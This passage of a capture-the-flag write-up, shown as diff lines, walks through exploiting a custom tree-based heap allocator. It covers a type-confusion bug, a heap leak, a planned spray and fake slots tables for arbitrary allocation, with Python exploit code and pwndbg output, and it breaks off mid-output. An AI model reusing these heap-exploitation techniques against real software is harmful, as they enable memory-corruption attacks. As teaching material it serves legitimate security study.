+
+And having a double free also wouldn't corrupt any linked list because there are
+no lists in the allocator to begin with.
+
+However, take a look at the logic here:
+
+```c title="tree.c" showLineNumbers startLineNumber=240
+  if (remaining_depth == 0) {
+    // reached the object to free
+    // victim will be an object, we already checked in tbp_free earlier
+    tbp_obj_t *victim = UNTAG_PTR(victim_tagged, tbp_obj_t);
+
+    if (victim->magic != OBJ_MAGIC) {
+      printf("warning: unknown magic %p\n", victim->magic);
+    }
+
+    // you are bugs!
+    memcpy(OBJ_TO_MEM(victim), "BUGS\x00", 5);
+
+    // mark obj as free
+    node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+  }
+```
+
+Once `remaining_depth == 0`, we assume that the victim is an object, and don't
+double-check the magic value to ensure this is the case. This should have worked
+since we checked the type of the slot earlier in `tbp_free`, but because now
+we might target a different slot due to the id bug, we can cause a type
+confusion on this victim.
+
+Therefore, we need to setup a depth 4 node such that it has a child node at idx
+0 and a child object at idx 1. On attempting to free the child object at idx 1,
+the id bug will trigger and free the child node instead, converting the child
+node into `TBP_OBJ | TBP_EMPTY`. Now, our child node has been marked as an
+object, even though it's actually a node!
+
+## Wallfacer
+
+> One more thing: To derive a basic picture of cosmic sociology from these two
+> axioms, you need two other important concepts: chains of suspicion and the
+> technological explosion.
+
+Compare the structures of `tbp_obj_t` and `tbp_node_t`:
+
+```ansi title="tbp_obj_t"
+[34m0x555555d5c0c0[39m:	0x00001111dead0020	0x0000000000000001
+[34m0x555555d5c0d0[39m:	0x0000000a66647361	0x0000000000000000
+```
+
+```ansi title="tbp_node_t"
+[34m0x555555d5c0c0[39m:	0x0000555555d5c2d0	0x0001beef00000001
+[34m0x555555d5c0d0[39m:	0x0000000a66647361	0x0000000000000000
+```
+
+Our goal is now to leak the slots pointer via a fake object. Let's first write
+our wrapper functions and setup the node.
+
+Here, we will spray all chunks until all depth 4 objects are allocated. Then, we
+will allocate 2 chunks manually, which should end up at the first and second
+slots of the first depth 4 node. Lastly, we allocate the rest of the depth 5
+objects, and allocate one more depth 6 object, which will convert our first
+depth 5 object into a node.
+
+```py title="solve.py"
+spray = 16 + 16**2 + 16**3 + 16**4
+bulk_alloc(0x10, spray)
+
+alloc(0x10, 0x20066, b"victim")
+alloc(0x10, 0x20067, b"attacker")
+bulk_alloc(0x10, 16**5 - 2 + 1)
+```
+
+Let's see if everything was set up correctly.
+
+```ansi title="tree->slots[0]->slots[0]->slots[0]->slots[0]->slots"
+[22;1;32mpwndbg> [22;39mtel 0x555556028cd0
+00:0000│ [22;1m   [22m [34m0x555556028cd0[39m —▸ [34m0x555556028d6a[39m ◂— 0x69760001beef0000
+01:0008│ [22;1m   [22m [34m0x555556028cd8[39m —▸ [34m0x555556028d85[39m ◂— 0x5000000
+02:0010│ [22;1m   [22m [34m0x555556028ce0[39m —▸ [34m0x555556028da5[39m ◂— 0x5000000
+03:0018│ [22;1m   [22m [34m0x555556028ce8[39m —▸ [34m0x555556028dc5[39m ◂— 0x5000000
+04:0020│ [22;1m   [22m [34m0x555556028cf0[39m —▸ [34m0x555556028de5[39m ◂— 0x5000000
+05:0028│ [22;1m   [22m [34m0x555556028cf8[39m —▸ [34m0x555556028e05[39m ◂— 0x5000000
+06:0030│ [22;1m   [22m [34m0x555556028d00[39m —▸ [34m0x555556028e25[39m ◂— 0x5000000
+07:0038│ [22;1m   [22m [34m0x555556028d08[39m —▸ [34m0x555556028e45[39m ◂— 0x5000000[m
+```
+
+As we can see, the first slot is now a node, while the second slot is an
+allocated object. Let's now try to free the second slot.
+
+```ansi title="tree->slots[0]->slots[0]->slots[0]->slots[0]->slots"
+[22;1;32mpwndbg> [22;39mtel 0x555556028cd0
+00:0000│ [22;1m   [22m [34m0x555556028cd0[39m —▸ [34m0x555556028d66[39m ◂— 0xbeef000000050000
+01:0008│ [22;1m   [22m [34m0x555556028cd8[39m —▸ [34m0x555556028d85[39m ◂— 0x5000000
+02:0010│ [22;1m   [22m [34m0x555556028ce0[39m —▸ [34m0x555556028da5[39m ◂— 0x5000000
+03:0018│ [22;1m   [22m [34m0x555556028ce8[39m —▸ [34m0x555556028dc5[39m ◂— 0x5000000
+04:0020│ [22;1m   [22m [34m0x555556028cf0[39m —▸ [34m0x555556028de5[39m ◂— 0x5000000
+05:0028│ [22;1m   [22m [34m0x555556028cf8[39m —▸ [34m0x555556028e05[39m ◂— 0x5000000
+06:0030│ [22;1m   [22m [34m0x555556028d00[39m —▸ [34m0x555556028e25[39m ◂— 0x5000000
+07:0038│ [22;1m   [22m [34m0x555556028d08[39m —▸ [34m0x555556028e45[39m ◂— 0x5000000[m
+```
+
+Our node has been converted to `TBP_OBJ | TBP_EMPTY`! Let's also check the
+contents of the victim object:
+
+```ansi title="victim"
+[22;1;32mpwndbg> [22;39mp *(tbp_obj_t *)0x555556028d60
+[36m$1[39m = {
+  [36msize[39m = 0x8cd0,
+  [36mmagic[39m = 0x58a2,
+  [36mid[39m = 0x5555,
+  [36mdepth[39m = 0x5
+}[m
+```
+
+We can see that id, magic, and size contains our heap leak, in that order.
+
+magic is quite easy: the program prints out the warning, so we can simply read
+the leak.
+
+id is not so easy: the only time we get to reference id is during `tbp_free`.
+This means that the id of our victim object is now pointing to another object
+entirely. This object must have id 0x05555 (as per above) and depth 5. We can
+detect when an object has been freed by reading the contents of the object; it
+will be replaced with "BUGS" upon freeing. So, when we attempt to free victim
+object, instead of freeing victim, it will free some other chunk at depth 5,
+at `tree->slots[5]->slots[5]->slots[5]->slots[5]->slots[0]`. Then, we can
+observe the effect to this affected object by enumerating all the objects we've
+initialized, and checking each one to see if it's been overwritten to "BUGS".
+This will allow us to determine the location of the affected chunk, and then we
+can derive the id of the victim chunk.
+
+To reduce the number of objects we need to spray, we can omit the spray on the
+depth 4 trees; all heap addresses always start with 0x5. We can further reduce
+the spray by limiting the spray on the depth 3 trees to 0x5 and 0x6; heap
+address are most commonly restricted to these digits.
+
+For size: since we only have 1 nibble of entropy, it is an option to just ignore
+the leak and bruteforce it later. _It's part of the plan._ (Our setup later in
+the exploit will make it such that this value can be bruteforced without
+crashing.)
+
+> In the dead, lonely, cold blackness, he saw the truth of the universe.
+
+Now, let's craft the first part of the exploit - getting our heap leak.
+
+First, we must create the conditions necessary to trigger the id bug, by
+spraying the aforementioned chunks. At the same time, we need to seed the
+depth 5 chunks with our detection mechanism.
+
+```py title="solve.py"
+# setup spray to fill up depths 1 to 4
+spray = 16 + 16**2 + 16**3 + 16**4
+print(f"spraying {spray} chunks")
+bulk_alloc(0x10, spray)
+
+# now, the tree should be completely full from depths 1 to 4
+# assign a magic value to the first child of each 6th depth 4 tree
+# (since heap value always starts with 0x5)
+
+# specially handle the first depth 5 tree first
+# for the first depth 5 node, this is our victim node later
+# keep a reference to the 2nd slot of this node
+alloc(0x10, 0x20066, b"victim")
+alloc(0x10, 0x20067, b"attacker")
+bulk_alloc(0x10, 14) # finish this node
+
+# move to the 6th depth 4 tree for this depth 3 tree (0x5000)
+bulk_alloc(0x10, 0x10 * 4)
+# allocate the magic value
+alloc(0x10, 0x0, b"0")
+# then finish up the depth 4 tree
+bulk_alloc(0x10, 15)
+# and finish up the depth 3 tree
+bulk_alloc(0x10, 0x10 * 10)
+
+# jump to 0x4ff
+bulk_alloc(0x10, 0x10 * 16 * 0x4ff)
+
+# do the same for the rest of the nodes
+for i in range(0x500, 0x700):
+    print(hex(i))
+    bulk_alloc(0x10, 0x10 * 5)
+    alloc(0x10, i, str(i).encode())
+    bulk_alloc(0x10, 15 + 0x10 * 10)
+
+# fill to end
+bulk_alloc(0x10, 0x10 * 16 * (0x1000 - 0x700))
+```
+
+Then, we need to trigger the id bug, converting a node into an object.
+
+```py title="solve.py"
+# now, depth 5 should be completely filled with objs
+# insert the 2 victim nodes
+# inside a depth 5 node, we want the following setup:
+# - leaf 0: node type
+# - leaf 1: obj type
+# then when we try to free leaf 1 (which has id 0x0000 due to truncation), it will free leaf 0 as an obj instead
+# this will turn leaf 0 into type obj
+alloc(0x10, 0x20068, b"a") # turn leaf 0 into node type
+free(0x20067) # free leaf 1
+```
+
+Immediately after freeing the victim node, we can obtain the first part of the leak:
+
+```ansi title="python3 solve.py LOCAL GDB"
+[[22;1;34m*[22;39m] Switching to interactive mode
+ idx > warning: unknown magic 0x58a2
+1. alloc obj
+2. bulk alloc obj
+3. edit obj
+4. view obj
+5. free obj
+choice > [22;1;31m$[m
+```
+
+```py title="solve.py"
+# get partial heap leak via the warning for magic value
+p.recvuntil(b"warning: unknown magic ")
+heap_leak_1 = int(p.recvline(), 16)
+```
+
+Next, we will reallocate and free the victim node (now object). On freeing the
+object, we will cause the other "entangled" object to be freed instead.
+
+```py title="solve.py"
+# now, the leaf 0 node should be a free obj
+# we can reclaim and free it again to leak the second part of heap leak
+alloc(0x10, 0x20069, b"reclaim")
+free(0x20069)
+```
+
+Now, we need to determine which other object it was that had our victim object's
+id, in order to obtain our second heap leak. Sometimes, this search will fail
+because we got unlucky with the heap address; that's okay, we have all the time
+in the universe to re-run the exploit.
+
+```ansi title="reclaim freeing our seeded object"
+[22;1;32mpwndbg> [22;39mtel 0x555556028d60
+00:0000│ [22;1m   [22m [34m0x555556028d60[39m ◂— 0x5555dead0020 /* ' ' */
+01:0008│ [22;1m   [22m [34m0x555556028d68[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x555556028d70[39m ◂— 'reclaim\n'
+[22;1;32mpwndbg> [22;39mtel 0x555556e28c80
+00:0000│ [22;1m   [22m [34m0x555556e28c80[39m ◂— 0x5555dead0020 /* ' ' */
+01:0008│ [22;1m   [22m [34m0x555556e28c88[39m ◂— 5
+02:0010│ [22;1m   [22m [34m0x555556e28c90[39m ◂— 0x53475542 /* 'BUGS' */[m
+```
+
+```py title="solve.py"
+# although we attempted to free reclaim, it actually freed some other chunk based on the value of heap leak
+# it should be overwritten with bugs
+heap_leak_2 = 0
+for i in range(0x500, 0x700):
+    view(i)
+    a = p.recvline()
+    print(a)
+    if b"BUGS" in a:
+        heap_leak_2 = i
+        break
+else:
+    print("not found")
+    exit()
+```
+
+Note here that the way the indexing works, the number that we get doesn't
+necessary correspond to the heap leak directly. For example, below where the
+id we want to retrieve is 0x5560:
+
+```ansi title="stored value for chunk with id 0x5560"
+[22;1;32mpwndbg> [22;39mtel 0x5560d8743d60
+00:0000│ [22;1m   [22m [34m0x5560d8743d60[39m —▸ [34m0x5560db143cd0[39m —▸ [34m0x5560db143d65[39m ◂— 0x6000000
+01:0008│ [22;1m   [22m [34m0x5560d8743d68[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x5560d8743d70[39m ◂— 0xa6d0053475542 /* 'BUGS' */
+03:0018│ [22;1m   [22m [34m0x5560d8743d78[39m ◂— 0
+04:0020│ [22;1m   [22m [34m0x5560d8743d80[39m ◂— 0xdead0020 /* ' ' */
+05:0028│ [22;1m   [22m [34m0x5560d8743d88[39m ◂— 5
+06:0030│ [22;1m   [22m [34m0x5560d8743d90[39m ◂— 'attacker\n'
+07:0038│ [22;1m   [22m [34m0x5560d8743d98[39m ◂— 0xa /* '\n' */
+[22;1;32mpwndbg> [22;39mtel 0x5560d9474680
+00:0000│ [22;1m   [22m [34m0x5560d9474680[39m ◂— 0x5560dead0020 /* ' ' */
+01:0008│ [22;1m   [22m [34m0x5560d9474688[39m ◂— 5
+02:0010│ [22;1m   [22m [34m0x5560d9474690[39m ◂— 0xa36383231 /* '1286\n' */
+03:0018│ [22;1m   [22m [34m0x5560d9474698[39m ◂— 0
+04:0020│ [22;1m   [22m [34m0x5560d94746a0[39m ◂— 0x5560dead0020 /* ' ' */
+05:0028│ [22;1m   [22m [34m0x5560d94746a8[39m ◂— 5
+06:0030│ [22;1m   [22m [34m0x5560d94746b0[39m ◂— 0
+07:0038│ [22;1m   [22m [34m0x5560d94746b8[39m ◂— 0
+[22;1;32mpwndbg> [22;39mp/x 1286
+[36m$1[39m = 0x506[m
+```
+
+We can see that even though the id is 0x5560, the stored value during
+enumeration is 0x506 (1286). We did omit the first nibble intentionally, but it
+also swapped the positions of the third and fourth nibbles. When piecing
+together the heap leak, we need to account for such strange cases.
+
+```py title="solve.py"
+# need to rearrange nibbles due to nature of indexing mechanism
+print(hex(heap_leak_2))
+heap_leak_2 = (heap_leak_2 & 0xf00) | ((heap_leak_2 & 0x0f) << 4) | ((heap_leak_2 & 0xf0) >> 4)
+top_4_nibbles = (0x5 << 12) | heap_leak_2
+print(hex(top_4_nibbles))
+
+heap_leak = (top_4_nibbles << 32) | (heap_leak_1 << 16) - 0x2cc4000
+print(hex(heap_leak_2), hex(heap_leak_1))
+print(f"{hex(heap_leak) = }")
+```
+
+While our leak may not correspond exactly to the heap base, we have a rough
+guess (at worst, within 0xf000). In the grand scheme of things, that number is
+miniscule.
+
+```ansi title="python3 solve.py LOCAL GDB"
+b'1280\n'
+b'1281\n'
+b'1282\n'
+b'1283\n'
+b'1284\n'
+b'1285\n'
+b'1286\n'
+b'1287\n'
+b'1288\n'
+b'1289\n'
+b'1290\n'
+b'1291\n'
+b'1292\n'
+b'1293\n'
+b'1294\n'
+b'BUGS\n'
+0x50f
+0x55f0
+0x5f0 0xebd4
+hex(heap_leak) = '0x55f0e907c000'
+```
+
+```ansi title="vmmap"
+[22;1;32mpwndbg> [22;39mvmmap
+LEGEND: [33mSTACK[39m | [34mHEAP[39m | [31mCODE[39m | [35mDATA[39m | [31;4mWX[39;24m | RODATA
+             Start                End Perm     Size  Offset File (set vmmap-prefer-relpaths on)
+    0x55f0bd0b8000     0x55f0bd0b9000 r--p     1000       0 tree-body-problem_patched
+[31m    0x55f0bd0b9000     0x55f0bd0bb000 r-xp     2000    1000 tree-body-problem_patched
+[39m    0x55f0bd0bb000     0x55f0bd0bc000 r--p     1000    3000 tree-body-problem_patched
+    0x55f0bd0bc000     0x55f0bd0bd000 r--p     1000    3000 tree-body-problem_patched
+[35m    0x55f0bd0bd000     0x55f0bd0be000 rw-p     1000    4000 tree-body-problem_patched
+    0x55f0bd0be000     0x55f0bd8be000 rw-p   800000       0 [anon_55f0bd0be]
+    0x55f0bd8be000     0x55f0bd8c0000 rw-p     2000    7000 tree-body-problem_patched
+[34m    0x55f0e907f000     0x55f0ebd5b000 rw-p  2cdc000       0 [heap]
+[39m    0x7fcaa4c00000     0x7fcaa4c28000 r--p    28000       0 libc.so.6
+[31m    0x7fcaa4c28000     0x7fcaa4dc0000 r-xp   198000   28000 libc.so.6
+[39m    0x7fcaa4dc0000     0x7fcaa4e0e000 r--p    4e000  1c0000 libc.so.6
+    0x7fcaa4e0e000     0x7fcaa4e12000 r--p     4000  20e000 libc.so.6
+[35m    0x7fcaa4e12000     0x7fcaa4e14000 rw-p     2000  212000 libc.so.6[m
+```
+
+As can be seen, our heap leak is mostly correct except for the fourth last nibble.
+
+## Photoid
+
+> "Dark forest attacks all share two qualities: one, they're casual; two,
+> they're economical."
+
+Now that we have our heap leak, how should we proceed?
+
+The next step is obviously to get our libc leak. Since a slots pointer will
+never be in libc region, we cannot use this avenue for libc leak anymore.
+Instead, we will need to rely on an arb read.
+
+Inspect the following portion of code from `__free_obj`:
+
+```c title="tree.c" showLineNumbers startLineNumber=259
+    // only for children nodes, check if all leaves are free
+    for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+      if (PTR_TAG(victim->slots[i]) != (TBP_OBJ | TBP_EMPTY)) {
+        // mark the victim node as partial
+        node->slots[idx] = TAG_PTR(victim, TBP_NODE | TBP_EMPTY);
+        return;
+      }
+    }
+```
+
+Here, after locating the target object to be freed, we check if the victim node
+consists of all empty objects or not. If a non-empty object is found, then the
+victim node is immediately tagged as `TBP_NODE | TBP_EMPTY` in its parent. This
+allows the allocator to identify this node as one that has potential objects to
+be allocated.
+
+Unfortunately, it suffers from a similar assumption as earlier: that the victim
+node is indeed of type `TBP_NODE`, while it could be `TBP_OBJ` because of our id
+primitive. For now, let's not concern ourselves with implementation details yet.
+
+After this primitive is performed, an object will contain id, magic, and size in
+place of the slots pointer. In other words, the combination of these three
+fields will result in a fake slots pointer for us. We can control id to whatever
+value we want, but not magic or size. For objects, magic will always be 0xdead;
+for size, it will be some multiple of 0x10 between 0x20 and 0x1f0 inclusive. So,
+our fake slots ptr may look something like, say, 0x5555dead01f0, where
+0x5555 must be changed to the correct heap base address, and 0xdead01f0 is
+always constant.
+
+How can we make this pointer point to a valid heap address? Indeed, we must
+spray the heap, causing it to grow until we reach 0x5555dead01f0 (let's call
+this the 0xdead spray). This is not an easy matter, since the number of chunks
+we need to spray varies depending on the value of the heap base. However, since
+we already know heap base, and the number of chunks we allocated up till this
+point is constant, we can also calculate the offset of the top chunk, and from
+there calculate roughly how many chunks we need to spray to cross
+0x5555dead01f0.
+
+Within this spray, we will place fake slots tables near our target address.
+These fake slots tables will simply contain chunks pointing to our desired arb
+read/write. Then, when the allocator attempts to allocate a chunk from this
+node, it will use our poisoned value instead, granting us an arb alloc and thus
+arb r/w.
+
+## The Staircase Program
+
+> "You must advance, stop at nothing to advance!"
+
+Let us now concern ourselves with the implementation of the arb read.
+
+First, we need to see where to plant our unsorted pointer. Definitely, we will
+allocate a really large mem store using an appropriate size, then remainder this
+mem store using a slightly smaller size (and trim using more slots tables if
+necessary) until we have a remainder chunk too small to accidentally service
+anything else. However, since the starting tree always uses a 0x20 chunk, once
+this remainder chunk is created, no new trees can be created until we get our
+arb read, or we risk losing the unsorted chunk. To avoid this, I decided to
+place the unsorted chunk after our spray to 0xdead, but that meant that it would
+be necessary to re-leak (or calculate, if possible) the address of the unsorted
+chunk, since it would be a variable offset from the heap base.
+
+If this is the case, then perhaps what we can do is to first initialize the tree
+that we'll use for the unsorted leak before the 0xdead spray, then after the
+0xdead spray, continue to use this tree to create the unsorted chunk, converting
+one of the objects in this tree into a node. Then, since we have the heap leak
+(within 0xf000) of the first heap region, we can read the slots pointer of the
+newly-created node, which will give us a heap leak for the second heap region.
+From here, we can free our unsorted chunk and perform a second arb read to get
+our libc leak.
+
+Now, how shall we perform the `TBP_OBJ` to `TBP_NODE` primitive? Let's think
+about what it means to get the allocator to free a child object from a node,
+which is also marked as an object and contains object metadata. 
+
+The child object will have its id pointing to the victim node at some point in
+the traversal. This could be done legitimately (ie. the child object really does
+belong to the victim node, but the victim node has been converted to an object),
+or it could be done via the id bug too (the child object belongs to some depth 5
+node in idx 1, then because of the indexing bug it attempts to traverse the
+depth 5 object in idx 0).
+
+Either way, at this point, when the allocator attempts to traverse down the
+victim object, it will parse the combination of id, magic and size as a slots
+pointer. Therefore, at the point of triggering the primitive, we must already
+have set up the fake slots table for the allocator to access. The allocator will
+then attempt to free the slot (probably at idx 0), and then mark the path to
+this object as available so we can use it for allocation later. And that's our
+arb alloc primitive!
+
+---
+
+Let's begin the implementation of the libc leak. First, create the tree that
+will be used for libc leak:
+
+```py title="solve.py"
+# prepare a libc leak for ourselves, will use this later
+for i in range(0x30000, 0x30000+0x10):
+    alloc(0x1c0, i, b"future libc leak")
+```
+
+```ansi title="pivot from first heap region to second heap region"
+[22;1;32mpwndbg> [22;39mtel 0x555558a28f90
+00:0000│ [22;1m   [22m [34m0x555558a28f90[39m —▸ [34m0x555558a29025[39m ◂— 0x1000000
+01:0008│ [22;1m   [22m [34m0x555558a28f98[39m —▸ [34m0x555558a291f5[39m ◂— 0x1000000
+02:0010│ [22;1m   [22m [34m0x555558a28fa0[39m —▸ [34m0x555558a293c5[39m ◂— 0x1000000
+03:0018│ [22;1m   [22m [34m0x555558a28fa8[39m —▸ [34m0x555558a29595[39m ◂— 0x1000000
+04:0020│ [22;1m   [22m [34m0x555558a28fb0[39m —▸ [34m0x555558a29765[39m ◂— 0x1000000
+05:0028│ [22;1m   [22m [34m0x555558a28fb8[39m —▸ [34m0x555558a29935[39m ◂— 0x1000000
+06:0030│ [22;1m   [22m [34m0x555558a28fc0[39m —▸ [34m0x555558a29b05[39m ◂— 0x1000000
+07:0038│ [22;1m   [22m [34m0x555558a28fc8[39m —▸ [34m0x555558a29cd5[39m ◂— 0x1000000
+[22;1;32mpwndbg> [22;39mtel 0x555558a291f0
+00:0000│ [22;1m   [22m [34m0x555558a291f0[39m ◂— 0x1dead01d0
+01:0008│ [22;1m   [22m [34m0x555558a291f8[39m ◂— 1
+02:0010│ [22;1m   [22m [34m0x555558a29200[39m ◂— 'future libc leak\n'
+03:0018│ [22;1m   [22m [34m0x555558a29208[39m ◂— 'ibc leak\n'
+04:0020│ [22;1m   [22m [34m0x555558a29210[39m ◂— 0xa /* '\n' */
+05:0028│ [22;1m   [22m [34m0x555558a29218[39m ◂— 0
+... ↓     2 skipped
+[22;1;32mpwndbg> [22;39mdist 0x555555d5c000 0x555558a291f0
+0x555555d5c000->0x555558a291f0 is 0x2ccd1f0 bytes (0x599a3e words)[m
+```
+
+The slots table for this tree will be created as shown above. As stated, our
+goal is to read the slots pointer of a node from here. Note that if we use the
+first node to create the unsorted chunk by freeing all the slots in the node,
+triggering the node to object conversion, then we can't leak the address of the
+unsorted chunk from the first node, because the slots pointer leak will be
+overwritten by the object's metadata. We can instead leak the slots pointer from
+the second node, which should be somewhat adjacent to our unsorted chunk if we
+allocate it right after we allocate the first node. As shown above, the address
+of the second chunk is at offset 0x2ccd1f0 from the heap base. At the moment,
+this address does not contain our slots pointer, but it will soon, after we're
+done with the 0xdead spray.
+
+Now that we've planted our pivot to the second heap region, we will create the
+tree that will be used for our arb alloc. First, we will spray objects until all
+depth 4 slots are objects, as per before. This time, instead of placing our
+victim and attacker in the first depth 4 node, we will need to place them in the
+id corresponding to the top 4 nibbles of the heap leak. This way, when we fill
+up the metadata of victim with object metadata, the id will correspond to our
+heap leak.
+
+```py title="solve.py"
+# as we have heap leak, we can forge our own chunks in fake slot arrays now
+# set up new tree with big chunks
+spray = 16 + 16**2 + 16**3 + 16**4
+print(f"spraying {spray} chunks")
+bulk_alloc(0x1e0, spray)
+
+# we want to make it such that after the victim node changes from TBP_NODE | TBP_EMPTY
+# to TBP_OBJ | TBP_FULL, then we can free one of the children nodes from this victim node
+# and that would cause the allocator to parse the combination of magic and id
+# as a slots pointer
+# for that we need to choose the correct id such that it points to a region we can control
+desired_id = top_4_nibbles
+desired_id = (desired_id & 0xf000) | (desired_id & 0x0f00) >> 8 | (desired_id & 0x00f0) | (desired_id & 0x000f) << 8
+# desired_id = int(hex(top_4_nibbles)[2:][::-1], 16)
+print(f"{hex(desired_id) = }")
+spray = 16 * desired_id
+bulk_alloc(0x1e0, spray)
+
+# now specially handle the 1st and 2nd slot of the node at desired_id
+alloc(0x1e0, 0x40066, b"victim")
+alloc(0x1e0, 0x40067, b"attacker")
+bulk_alloc(0x1e0, 14)
+
+# fill up the rest of the level 5 nodes
+remaining = 0xffff - desired_id
+spray = 16 * remaining
+bulk_alloc(0x1e0, spray)
+```
+
+After we've filled up all the depth 5 slots with objects, we need to insert a
+depth 6 object into our victim. To do this, we need to spray depth 6 objects
+before we convert the victim object into a victim node. Here, the spray size is
+`16 * desired_id`, as each 16 allocations will fill up the first depth 5 node of
+each depth 4 node (you can trace the allocation logic yourself). Therefore, our
+spray size should be 16 times however many depth 4 nodes we need to fill to
+reach our target object, which is in this case calculated as below.
+
+After reaching our desired id, we will then allocate an object into our victim
+depth 5 node, which will be used later for the obj to node conversion.
+
+Lastly, we trigger the bug on our victim node, converting it into `TBP_OBJ |
+TBP_EMPTY`. We also re-allocate this chunk, filling up the metadata with object
+metadata and preparing to spray our fake slots pointer.
+
+```py
+# now re-cycle back to just before our desired_id level 5 node
+desired_id = int(hex(top_4_nibbles)[2:][::-1], 16)
+print(f"{hex(desired_id) = }")
+spray = 16 * (desired_id) # this will fill up the first depth 5 node of each depth 4 node
+bulk_alloc(0x1e0, spray)
+top_chunk += desired_id * (0x1f10 + 0x90)
+
+# then allocate an object into this guy
+alloc(0x1e0, 0x40068, b"trigger node to obj")
+
+# convert victim to TBP_OBJ | TBP_EMPTY
+free(0x40067)
+
+# convert victim to TBP_OBJ | TBP_FULL
+# this will also initialize the victim node metadata
+# overwriting it to become 0xXXXXdead01f0
+alloc(0x1e0, 0x4006a, b"initialize")
+```
+
+Here's what the slots table of the depth 4 node at idx 0x5555 looks like before
+we trigger the node to obj primitive:
+
+```ansi title="before freeing attacker"
+[22;1;32mpwndbg> [22;39mtel 0x555565490710
+00:0000│ [22;1m   [22m [34m0x555565490710[39m —▸ [34m0x5555654907aa[39m ◂— 0x69760001beef0000
+01:0008│ [22;1m   [22m [34m0x555565490718[39m —▸ [34m0x555565490995[39m ◂— 0x5000055 /* 'U' */
+02:0010│ [22;1m   [22m [34m0x555565490720[39m —▸ [34m0x555565490b85[39m ◂— 0x5000055 /* 'U' */
+03:0018│ [22;1m   [22m [34m0x555565490728[39m —▸ [34m0x555565490d75[39m ◂— 0x5000055 /* 'U' */
+04:0020│ [22;1m   [22m [34m0x555565490730[39m —▸ [34m0x555565490f65[39m ◂— 0x5000055 /* 'U' */
+05:0028│ [22;1m   [22m [34m0x555565490738[39m —▸ [34m0x555565491155[39m ◂— 0x5000055 /* 'U' */
+06:0030│ [22;1m   [22m [34m0x555565490740[39m —▸ [34m0x555565491345[39m ◂— 0x5000055 /* 'U' */
+07:0038│ [22;1m   [22m [34m0x555565490748[39m —▸ [34m0x555565491535[39m ◂— 0x5000055 /* 'U' */
+[22;1;32mpwndbg> [22;39mtel 0x5555654907a0
+00:0000│ [22;1m   [22m [34m0x5555654907a0[39m —▸ [34m0x555584e90710[39m —▸ [34m0x555584e907a5[39m ◂— 0x6000055 /* 'U' */
+01:0008│ [22;1m   [22m [34m0x5555654907a8[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x5555654907b0[39m ◂— 0xa6d6974636976 /* 'victim\n' */
+03:0018│ [22;1m   [22m [34m0x5555654907b8[39m ◂— 0
+... ↓     4 skipped
+[22;1;32mpwndbg> [22;39mtel 0x555565490990
+00:0000│ [22;1m   [22m [34m0x555565490990[39m ◂— 0x5555dead01f0
+01:0008│ [22;1m   [22m [34m0x555565490998[39m ◂— 5
+02:0010│ [22;1m   [22m [34m0x5555654909a0[39m ◂— 'attacker\n'
+03:0018│ [22;1m   [22m [34m0x5555654909a8[39m ◂— 0xa /* '\n' */
+04:0020│ [22;1m   [22m [34m0x5555654909b0[39m ◂— 0
+... ↓     3 skipped[m
+```
+
+Upon freeing attacker, victim becomes an object:
+
+```ansi title="after freeing attacker"
+[22;1;32mpwndbg> [22;39mtel 0x555565490710
+00:0000│ [22;1m   [22m [34m0x555565490710[39m —▸ [34m0x5555654907a6[39m ◂— 0xbeef000000050000
+01:0008│ [22;1m   [22m [34m0x555565490718[39m —▸ [34m0x555565490995[39m ◂— 0x5000055 /* 'U' */
+02:0010│ [22;1m   [22m [34m0x555565490720[39m —▸ [34m0x555565490b85[39m ◂— 0x5000055 /* 'U' */
+03:0018│ [22;1m   [22m [34m0x555565490728[39m —▸ [34m0x555565490d75[39m ◂— 0x5000055 /* 'U' */
+04:0020│ [22;1m   [22m [34m0x555565490730[39m —▸ [34m0x555565490f65[39m ◂— 0x5000055 /* 'U' */
+05:0028│ [22;1m   [22m [34m0x555565490738[39m —▸ [34m0x555565491155[39m ◂— 0x5000055 /* 'U' */
+06:0030│ [22;1m   [22m [34m0x555565490740[39m —▸ [34m0x555565491345[39m ◂— 0x5000055 /* 'U' */
+07:0038│ [22;1m   [22m [34m0x555565490748[39m —▸ [34m0x555565491535[39m ◂— 0x5000055 /* 'U' */
+[22;1;32mpwndbg> [22;39mtel 0x5555654907a0
+00:0000│ [22;1m   [22m [34m0x5555654907a0[39m —▸ [34m0x555584e90710[39m —▸ [34m0x555584e907a5[39m ◂— 0x6000055 /* 'U' */
+01:0008│ [22;1m   [22m [34m0x5555654907a8[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x5555654907b0[39m ◂— 0xa6d0053475542 /* 'BUGS' */
+03:0018│ [22;1m   [22m [34m0x5555654907b8[39m ◂— 0
+... ↓     4 skipped[m
+```
+
+And then on allocating the follow-up chunk, victim's metadata gets overwritten
+by object metadata:
+
+```ansi title="after allocating initialize"
+[22;1;32mpwndbg> [22;39mtel 0x555565490710
+00:0000│ [22;1m   [22m [34m0x555565490710[39m —▸ [34m0x5555654907a5[39m ◂— 0xef00000005000055 /* 'U' */
+01:0008│ [22;1m   [22m [34m0x555565490718[39m —▸ [34m0x555565490995[39m ◂— 0x5000055 /* 'U' */
+02:0010│ [22;1m   [22m [34m0x555565490720[39m —▸ [34m0x555565490b85[39m ◂— 0x5000055 /* 'U' */
+03:0018│ [22;1m   [22m [34m0x555565490728[39m —▸ [34m0x555565490d75[39m ◂— 0x5000055 /* 'U' */
+04:0020│ [22;1m   [22m [34m0x555565490730[39m —▸ [34m0x555565490f65[39m ◂— 0x5000055 /* 'U' */
+05:0028│ [22;1m   [22m [34m0x555565490738[39m —▸ [34m0x555565491155[39m ◂— 0x5000055 /* 'U' */
+06:0030│ [22;1m   [22m [34m0x555565490740[39m —▸ [34m0x555565491345[39m ◂— 0x5000055 /* 'U' */
+07:0038│ [22;1m   [22m [34m0x555565490748[39m —▸ [34m0x555565491535[39m ◂— 0x5000055 /* 'U' */
+[22;1;32mpwndbg> [22;39mtel 0x5555654907a0
+00:0000│ [22;1m   [22m [34m0x5555654907a0[39m ◂— 0x5555dead01f0
+01:0008│ [22;1m   [22m [34m0x5555654907a8[39m ◂— 0x1beef00000005
+02:0010│ [22;1m   [22m [34m0x5555654907b0[39m ◂— 'initialize\n'
+03:0018│ [22;1m   [22m [34m0x5555654907b8[39m ◂— 0xa657a /* 'ze\n' */
+04:0020│ [22;1m   [22m [34m0x5555654907c0[39m ◂— 0
